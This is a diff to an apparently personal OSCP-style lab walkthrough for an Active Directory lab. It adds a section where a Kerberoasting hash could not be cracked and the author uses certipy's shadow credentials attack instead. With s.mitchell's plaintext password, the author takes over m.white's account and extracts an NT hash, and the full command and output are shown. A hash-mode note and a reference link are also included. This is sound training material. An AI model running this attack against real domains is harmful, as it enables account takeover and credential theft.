@@ -285,6 +285,38 @@ USER=s.mitchell
 PASS=NewPass123!
 TUSER=m.white
 ```
+
+#### In this lab, the kerbroasting can't be cracked for me. So I learn the other way
+
+```
+certipy-ad shadow auto -u 's.mitchell@orion.local' -p 'NewPass123!' -account 'm.white' -dc-ip 10.0.0.5
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Targeting user 'm.white'
+[*] Generating certificate
+[*] Certificate generated
+[*] Generating Key Credential
+[*] Key Credential generated with DeviceID '48ba1955c73d4aaaa27639775cb2b778'
+[*] Adding Key Credential with device ID '48ba1955c73d4aaaa27639775cb2b778' to the Key Credentials for 'm.white'
+[*] Successfully added Key Credential with device ID '48ba1955c73d4aaaa27639775cb2b778' to the Key Credentials for 'm.white'
+[*] Authenticating as 'm.white' with the certificate
+[*] Certificate identities:
+[*]     No identities found in this certificate
+[*] Using principal: 'm.white@orion.local'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'm.white.ccache'
+[*] Wrote credential cache to 'm.white.ccache'
+[*] Trying to retrieve NT hash for 'm.white'
+[*] Restoring the old Key Credentials for 'm.white'
+[*] Successfully restored the old Key Credentials for 'm.white'
+[*] NT hash for 'm.white': 1b4f4e8d871ad063ffded46cc620bbf6
+                                                                                                                                                            
+┌──(kali㉿kali)-[~/git/oscp-walkthroughs/AD/Orion_Corp]
+└─$ 
+
+```
+
 ## Initial Access 
 
 ```
@@ -310,3 +342,5 @@ PASS=Summer2026!
 - `$krb5tgs$17$` 对应 `-m 19600`
 ```
 ## References
+
+- https://blog.wirehawksecurity.com/posts/orion/#access-as-mreeves
